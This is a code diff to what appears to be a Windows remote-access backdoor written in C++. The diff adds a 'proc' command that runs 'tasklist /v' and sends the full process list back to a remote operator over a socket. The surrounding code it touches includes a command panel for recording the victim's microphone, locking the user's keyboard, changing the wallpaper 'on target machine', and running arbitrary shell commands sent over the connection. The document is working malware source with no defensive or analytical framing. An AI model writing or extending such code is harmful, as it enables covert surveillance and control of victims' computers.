@@ -13,6 +13,7 @@
 #include <sstream>
 #include <iomanip>
 #include <mmsystem.h>
+#include <tlhelp32.h>
 
 #pragma comment(lib, "Shell32.lib")
 #pragma comment(lib, "ws2_32.lib")
@@ -90,6 +91,7 @@ int main() {
     addRow("wallpaper <path>", "set wallpaper on target machine");
     addRow("record <sec>", "record mic for x sec and save to a .wav");
     addRow("lockkeys <sec>", "lock all user's key input for x sec");
+    addRow("proc", "list all current running processes with their owners");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
@@ -835,6 +837,37 @@ int main() {
             continue;
         }
 
+        if (cleanCommand == "proc") {
+            FILE* newPipe = _popen("tasklist /v", "r");
+            string prompt = returnPrompt();
+            string eMsg = "\n[-] failed to open cmd pipe\r\n";
+            string startMsg = "\n[*] running proc scan.... (this might take a couple of minutes)\r\n";
+            send(sock, startMsg.c_str(), startMsg.length(), 0);
+
+            if (newPipe != NULL) {
+                char outputBuffer[1024];
+                string output;
+
+                while (fgets(outputBuffer, sizeof(outputBuffer), newPipe) != NULL) {
+                    output += outputBuffer;
+                }
+
+                _pclose(newPipe);
+
+                eMsg = "\n[+] successfully finished dumping all running procs\r\n";
+                send(sock, output.c_str(), output.length(), 0);
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            else {
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+        }
+
         FILE* pipe = _popen(commandBuffer, "r");
         if (pipe != NULL) {
             char outputBuffer[1024];
@@ -924,6 +957,7 @@ string returnCommandPannel() {
     addRow("wallpaper <path>", "set wallpaper on target machine");
     addRow("record <sec>", "record mic audio for x sec and save it to a .wav");
     addRow("lockkeys <sec>", "lock all user's key input for x sec");
+    addRow("proc", "list all current running processes with their owners");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
